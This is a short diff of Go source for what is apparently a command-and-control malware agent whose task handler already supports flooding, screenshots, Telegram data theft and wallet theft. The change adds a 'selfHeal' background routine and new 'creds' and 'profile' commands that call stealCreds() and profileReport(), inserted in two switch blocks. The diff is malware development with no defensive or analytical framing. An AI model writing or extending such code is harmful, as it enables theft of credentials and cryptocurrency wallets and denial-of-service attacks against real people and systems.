@@ -149,6 +149,7 @@ func Run() error {
 		a.client.SetKey(st.Token)
 	}
 
+	go a.selfHeal()
 	backoff := 2 * time.Second
 	for {
 		if err := a.session(); err == nil {
@@ -399,6 +400,10 @@ func (a *Agent) handle(t *c2.Task) {
 		payload = floodStop()
 	case "flood_status":
 		payload = floodStatus()
+	case "creds":
+		payload, herr = stealCreds()
+	case "profile":
+		payload, herr = profileReport()
 	case "wallets":
 		payload, herr = "wallets", error(nil)
 	case "browsers":
@@ -431,6 +436,10 @@ func (a *Agent) handle(t *c2.Task) {
 			parts, perr = shotParts()
 		case "steal":
 			parts, perr = stealTdata(true)
+		case "creds":
+			payload, herr = stealCreds()
+		case "profile":
+			payload, herr = profileReport()
 		case "wallets":
 			parts, perr = stealWallets()
 		default:
